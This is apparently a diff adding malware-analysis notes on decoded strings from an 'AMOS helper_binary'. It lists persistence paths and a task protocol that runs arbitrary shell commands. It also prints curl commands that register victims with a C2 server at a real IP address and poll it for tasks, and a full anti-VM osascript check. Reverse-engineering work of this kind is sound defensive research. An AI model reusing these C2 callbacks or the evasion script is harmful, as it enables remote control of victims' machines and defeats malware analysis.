@@ -1,0 +1,36 @@
+AMOS helper_binary — recovered obfuscated strings
+==================================================
+Decode chain:  tables/inline-hex  ->  bytes.fromhex  ->  custom-alphabet Base64  ->  plaintext
+
+custom Base64 alphabet (64): )_CFjlzuXZVP5!+Np-26dw$KGeTQn=A31E0DS9*kYB8&m?Ov(>c%#xrIgLhyMbfW
+
+[config / paths]
+/tmp/.botlock          single-instance lock; unlinked by the atexit self-delete handler
+/.username             suffix -> $HOME/.username   (stores C2-assigned id)
+/.id                   suffix -> $HOME/.id         (stores bot id)
+/.helper               suffix -> $HOME/.helper     (helper binary location)
+
+[C2 commands built at runtime]
+curl -s -X POST http://45.94.47.149/api/join/ -d '      register victim, body = '<id>'
+curl -s 'http://45.94.47.149/api/tasks/                 poll for tasks, URL + <id> + '
+rm -f                                                   uninstall prefix (delete; handler)
+
+[task protocol verbs / responses]
+pong                   heartbeat -> sleep 60s, keep polling
+execute;               run the following shell command via system()
+repeat;                keep polling
+delete;                self-uninstall (rm -f lock/helper/id) then exit
+
+[anti-VM osascript (run via system(), gates the whole payload)]
+osascript -e '
+set memData to do shell script "system_profiler SPMemoryDataType"
+set hardwareData to do shell script "system_profiler SPHardwareDataType"
+
+if memData contains "QEMU" or memData contains "VMware" or memData contains "KVM" or hardwareData contains "Z31FHXYQ0J" or hardwareData contains "C07T508TG1J2" or hardwareData contains "C02TM2ZBHX87" or hardwareData contains "Chip: Unknown" or hardwareData contains "Intel Core 2" then
+    set exitCode to 100
+else
+    set exitCode to 0
+end if
+
+do shell script "exit " & exitCode
+'
